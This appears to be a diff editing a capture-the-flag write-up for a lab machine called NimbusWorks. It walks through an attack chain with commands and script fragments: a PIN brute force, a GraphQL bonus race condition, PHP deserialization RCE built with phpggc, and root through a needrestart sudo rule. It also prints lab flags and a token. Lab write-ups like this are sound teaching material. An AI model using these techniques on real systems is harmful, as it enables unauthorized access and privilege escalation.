@@ -1,6 +1,8 @@
-## The box
+![cover](images/nimbusworks/cover.jpg)
 
-NimbusWorks is a hard Linux machine with a GraphQL app on 8080, a support bot gated by a PIN, a bonus system with a race condition, and an internal PHP ops console behind a token on 8081. The chain is a PIN brute, a claimBonus race on a virgin account, Monolog deserialization in the ops tool, and a config eval in needrestart under sudo. 80 points, both flags.
+## Overview
+
+NimbusWorks is a hard Linux machine, 80 points, both flags. A GraphQL web app on 8080 with a support bot gated by a PIN, a bonus system with a race condition, and an internal PHP ops console behind a token on 8081. The chain is a PIN brute, a claimBonus race on a virgin account, Monolog deserialization in the ops tool, and a config eval in needrestart under sudo.
 
 ## Recon
 
@@ -9,29 +11,32 @@ $ nmap -Pn -p- --min-rate 2000 -T4 10.10.100.234
 PORT     STATE SERVICE
 8080/tcp open  http-proxy
 8081/tcp open  blackice-icecap
+$ curl -s http://10.10.100.234:8080/login | grep -o "<title>[^<]*"
+<title>NimbusWorks - Internal Operations Platform</title>
 $ curl -s http://10.10.100.234:8081/
 Forbidden
 Missing or invalid access token. Unlock this from the NimbusWorks dashboard.
 ```
 
-The main app exposes a GraphQL API with three mutations: login, claimBonus and buyOpsAccess. The schema came straight from introspection:
+The main app exposes a GraphQL API. The schema came straight from introspection:
 
 ```bash
-$ curl -s -X POST http://10.10.100.234:8080/graphql \
-  -H 'Content-Type: application/json' \
+$ curl -s -X POST http://10.10.100.234:8080/graphql -H 'Content-Type: application/json' \
   -d '{"query":"{ __schema { mutationType { fields { name } } queryType { fields { name } } } }"}'
 {"data":{"__schema":{"mutationType":{"fields":[
   {"name":"login"},{"name":"claimBonus"},{"name":"buyOpsAccess"}]},
   "queryType":{"fields":[{"name":"me"},{"name":"directory"}]}}}}
 ```
 
-## The bot and the PIN
+Three mutations: login, claimBonus, buyOpsAccess. The dashboard has a support assistant, bob, behind a four digit PIN.
 
-The support assistant, bob, is gated by a four digit PIN. The PIN space is ten thousand and the app does not lock out, so a threaded brute force walks it in seconds:
+## Foothold: the PIN brute
+
+The PIN space is ten thousand and the app does not lock out, so a threaded brute force walks it in seconds:
 
 ```bash
 #!/usr/bin/env python3
-# brute_pin.py - threaded PIN brute against the login mutation
+# brute_pin.py - PIN brute against the login form
 import requests, sys
 
 target = "http://10.10.100.234:8080/login"
@@ -56,9 +61,19 @@ The PIN reseeds on every spawn, so this step is always a quick brute rather than
 
 ![the NimbusWorks login page with the brute forced PIN](images/nimbusworks/login_filled.png)
 
-## The race, claimBonus on a virgin account
+## Enumeration: the bonus handler
 
-The bonus handler checks your balance, sleeps 0.35 seconds, then writes the new balance. Two requests inside that window both pass the check. The important discovery is that this only works on a completely fresh account: after one normal sequential claim the backend stops honoring concurrent writes for that account, so the storm has to be the very first claim:
+Inside the assistant there is a loyalty bonus you can claim. The handler checks your balance, sleeps 0.35 seconds, then writes the new balance. Two requests inside that window both pass the check:
+
+```bash
+$ curl -s -X POST http://10.10.100.234:8080/graphql -H 'Content-Type: application/json' \
+  -d '{"query":"mutation { claimBonus { success balance message } }"}'
+{"data":{"claimBonus":{"balance":500,"message":"+500 credits","success":true}}}
+```
+
+The important discovery is that the race only works on a completely fresh account. After one normal sequential claim the backend stops honoring concurrent writes for that account, so the storm has to be the very first claim.
+
+## The race: claimBonus on a virgin account
 
 ```bash
 #!/usr/bin/env python3
@@ -110,9 +125,11 @@ $ curl -s -X POST http://10.10.100.234:8080/graphql -H 'Content-Type: applicatio
 {"message":"Ops Console unlocked","opsUrl":"?token=3f82cde4e2cac53f528065905a2c457d","success":true}
 ```
 
+8000 marks buys the ops access upgrade, which hands back a URL with a long lived token to the internal PHP app on 8081.
+
 ## Deserialization in the ops tool
 
-The ops tool on 8081 has a profile import that base64 decodes its input and feeds it straight to unserialize(). That is a PHP object injection with whatever gadget chains the vendor libraries offer. The app bundles Monolog 1.4.1, and the phpggc Monolog/RCE2 chain fits: a BufferHandler wrapping a handler whose close, flush and handle chain ends in call_user_func(system, cmd). The nested BufferHandler still fires on destruct:
+The ops tool has a profile import that base64 decodes its input and feeds it straight to unserialize(). That is a PHP object injection with whatever gadget chains the vendor libraries offer. The app bundles Monolog 1.4.1, and the phpggc Monolog/RCE2 chain fits: a BufferHandler wrapping a handler whose close, flush and handle chain ends in call_user_func(system, cmd). The nested BufferHandler still fires on destruct:
 
 ```bash
 $ phpggc Monolog/RCE2 system 'id; cat /home/svc_ops/user.txt' -b > payload.b64
@@ -124,7 +141,7 @@ nestcon{nimbusworks_user_c3fbe9dc5961}
 
 ![the ops console import returning command output and the user flag](images/nimbusworks/ops_import_rce.png)
 
-## Root, needrestart config eval
+## Privilege escalation: needrestart config eval
 
 svc_ops has one sudo rule:
 
@@ -151,8 +168,3 @@ root  nestcon{nimbusworks_root_95348560c503}
 ```
 
 The race lesson stuck with us: always attack a concurrency bug on a fresh instance, because a burned one may silently enforce the cap you are trying to break.
-
-## Custom PoCs used in this writeup
-
-- [poc/nimbusworks/brute_pin.py](poc/nimbusworks/brute_pin.py)
-- [poc/nimbusworks/fire_virgin.py](poc/nimbusworks/fire_virgin.py)
